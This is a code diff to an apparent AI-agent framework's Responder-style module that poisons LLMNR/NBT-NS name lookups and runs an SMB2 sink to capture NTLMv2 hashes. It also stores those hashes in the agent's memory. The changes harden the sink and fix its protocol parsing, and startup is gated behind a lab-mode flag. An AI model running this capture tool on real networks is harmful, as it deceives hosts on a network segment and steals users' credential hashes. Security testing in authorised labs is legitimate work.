@@ -384,21 +384,29 @@ def _store_capture(entry: dict[str, Any]) -> None:
                 p, f, 0o600)) as fh:
             fh.write(line)
         os.chmod(path, 0o600)
-    except Exception:  # noqa: BLE001 - persistence must never kill the engine 
+    except Exception:  # noqa: BLE001 - persistence must never kill the engine
         logging.getLogger(__name__).debug("swallowed exception in _store_capture", exc_info=True)
-    try:
-        from utils.memory_tools import remember_text
 
-        remember_text(
-            "NTLMv2 captured (responder, capture-only): "
-            f"{entry['hash_line']}",
-            namespace="responder",
-            memory_id=f"resp_cap_{entry['challenge_hex']}_"
-                      f"{entry['user']}_{int(entry['ts'])}",
-            important=True,
-        )
-    except Exception:  # noqa: BLE001 - memory write degrades, never blocks
-        logging.getLogger(__name__).debug("swallowed exception in _store_capture", exc_info=True)
+    # Offload the embedding/memory write so a slow or unreachable embedding
+    # server (60s timeout) never stalls the SMB2 handler's LOGON_FAILURE reply.
+    def _persist_memory() -> None:
+        try:
+            from utils.memory_tools import remember_text
+
+            remember_text(
+                "NTLMv2 captured (responder, capture-only): "
+                f"{entry['hash_line']}",
+                namespace="responder",
+                memory_id=f"resp_cap_{entry['challenge_hex']}_"
+                          f"{entry['user']}_{int(entry['ts'])}",
+                important=True,
+            )
+        except Exception:  # noqa: BLE001 - memory write degrades, never blocks
+            logging.getLogger(__name__).debug("swallowed exception in _store_capture", exc_info=True)
+
+    threading.Thread(
+        target=_persist_memory, name="responder-mem-write", daemon=True
+    ).start()
 
 
 # --- engines -----------------------------------------------------------------
@@ -493,6 +501,9 @@ class PoisonEngine:
 class SMB2CaptureSink:
     """TCP 445 self-contained sink: negotiate -> challenge -> capture -> deny."""
 
+    _MAX_CONCURRENT_CLIENTS = 32
+    _MAX_NBSS_LENGTH = 1_048_576  # 1 MiB cap per NBSS frame
+
     def __init__(self, iface_ip: str, port: int,
                  on_capture: Callable | None = None,
                  on_error: Callable | None = None) -> None:
@@ -503,6 +514,8 @@ class SMB2CaptureSink:
         self.sock: socket.socket | None = None
         self.thread: threading.Thread | None = None
         self._stop = threading.Event()
+        self._client_slots = threading.BoundedSemaphore(self._MAX_CONCURRENT_CLIENTS)
+        self._stats_lock = threading.Lock()
         self.smb1_seen = 0
 
     def start(self) -> None:
@@ -524,8 +537,21 @@ class SMB2CaptureSink:
                 continue
             except OSError:
                 break
+            if not self._client_slots.acquire(blocking=False):
+                try:
+                    conn.close()
+                except OSError:
+                    pass
+                continue
             threading.Thread(
-                target=self._serve, args=(conn, addr), daemon=True).start()
+                target=self._serve_guarded, args=(conn, addr), daemon=True
+            ).start()
+
+    def _serve_guarded(self, conn: socket.socket, addr: tuple[str, int]) -> None:
+        try:
+            self._serve(conn, addr)
+        finally:
+            self._client_slots.release()
 
     def _serve(self, conn: socket.socket, addr: tuple[str, int]) -> None:
         challenge = os.urandom(8)
@@ -537,7 +563,8 @@ class SMB2CaptureSink:
                     return
                 data = nb
                 if data[:4] != _SMB2_PROTO_ID:
-                    self.smb1_seen += 1  # SMB1 (0xFF 'SMB') — not wired in v1
+                    with self._stats_lock:
+                        self.smb1_seen += 1  # SMB1 (0xFF 'SMB') — not wired in v1
                     return
                 msg_id = struct.unpack_from("<Q", data, 24)[0]
                 command = struct.unpack_from("<H", data, 12)[0]  # MS-SMB2: Command@12
@@ -594,29 +621,38 @@ class SMB2CaptureSink:
                 pass
 
     @staticmethod
-    def _read_nbss(conn: socket.socket) -> bytes | None:
+    def _read_exact(conn: socket.socket, length: int) -> bytes | None:
+        """Read exactly ``length`` bytes from ``conn``, or None on EOF."""
+        buf = bytearray()
+        while len(buf) < length:
+            chunk = conn.recv(length - len(buf))
+            if not chunk:
+                return None
+            buf.extend(chunk)
+        return bytes(buf)
+
+    @classmethod
+    def _read_nbss(cls, conn: socket.socket) -> bytes | None:
         """Read one NBSS-framed SMB2 message; NetBIOS session requests
-        (0x81) are answered positive (0x82) and skipped — direct-hosting on
-        445 never sends them, but non-445/139-style clients do."""
+        (0x81) are answered positive (0x82 0x00 0x00 0x00) and skipped —
+        direct-hosting on 445 never sends them, but 139-style clients do."""
         for _ in range(8):  # at most a few preamble handshakes
-            head = conn.recv(4)
-            if len(head) < 4:
+            head = cls._read_exact(conn, 4)
+            if head is None:
                 return None
             nb_type = head[0]
-            (length,) = struct.unpack("!H", head[2:4])
-            if nb_type == 0x00:  # session message
-                data = b""
-                while len(data) < length:
-                    chunk = conn.recv(length - len(data))
-                    if not chunk:
-                        return None
-                    data += chunk
-                return data
-            if nb_type == 0x81:  # session request -> accept
-                payload = b""
-                while len(payload) < length:
-                    payload += conn.recv(length - len(payload))
-                conn.sendall(b"\x82\x00\x00")
+            if nb_type == 0x00:  # direct-hosted session message (24-bit length)
+                length = (head[1] << 16) | (head[2] << 8) | head[3]
+                if length > cls._MAX_NBSS_LENGTH:
+                    return None
+                return cls._read_exact(conn, length)
+            if nb_type == 0x81:  # session request -> 4-byte positive response
+                length = ((head[1] & 0x01) << 16) | (head[2] << 8) | head[3]
+                if length > cls._MAX_NBSS_LENGTH:
+                    return None
+                if cls._read_exact(conn, length) is None:
+                    return None
+                conn.sendall(b"\x82\x00\x00\x00")
                 continue
             return None  # 0x83 negative / unknown — not a session
         return None
@@ -747,36 +783,43 @@ def run_job_process(argv: list[str]) -> int:
 
     fh_log(f"responder job up: iface={iface_ip} llmnr={args.llmnr_port} "
            f"nbns={args.nbns_port} smb={args.smb_port}")
-    for eng in engines:
-        eng.start()
+    started: list[Any] = []
+    try:
+        for eng in engines:
+            eng.start()
+            started.append(eng)
+    except Exception:
+        for eng in started:
+            eng.stop()
+        raise
     try:
         while not stop_event.wait(timeout=5):
             pass  # heartbeat; engines are daemon threads
     finally:
         fh_log("responder job stopping")
-        for eng in engines:
+        for eng in started:
             eng.stop()
     return 0
 
 
 # --- framework tools ----------------------------------------------------------
 
-def _four45_capable() -> tuple[bool, str]:
-    """Fail-closed port-445 capability probe with the remediation string."""
+def _four45_capable(bind_ip: str = "0.0.0.0", port: int = SMB_PORT) -> tuple[bool, str]:
+    """Fail-closed SMB bind capability probe with the remediation string."""
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     try:
         s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-        s.bind(("0.0.0.0", SMB_PORT))
+        s.bind((bind_ip or "0.0.0.0", port))
         s.close()
         return True, ""
     except PermissionError:
         return False, (
-            f"TCP {SMB_PORT} is a privileged port: run the framework under a "
+            f"TCP {port} is a privileged port: run the framework under a "
             "user with that capability, or grant it: "
             "setcap cap_net_bind_service+ep <venv>/bin/python"
         )
     except OSError as e:
-        return False, f"TCP {SMB_PORT} bind failed: {e}"
+        return False, f"TCP {port} bind failed: {e}"
 
 
 @framework_tool(
@@ -812,7 +855,7 @@ def responders_start(
             "responder: LLMNR/NBT-NS poisoning is deceptive segment traffic — "
             'refused without SHAPING_LAB_MODE="1" in the root .env '
             "(lab gate).")
-    ok, why = _four45_capable()
+    ok, why = _four45_capable(bind_ip=iface or "0.0.0.0", port=int(smb_port))
     if not ok:
         from utils.scope_gate import ScopeGateError
 
@@ -884,6 +927,8 @@ def responders_captures(q: int = 20) -> dict[str, Any]:
 
 
 def _read_captures(limit: int) -> list[dict[str, Any]]:
+    if limit <= 0:
+        return []
     path = capture_file()
     if not path.is_file():
         return []
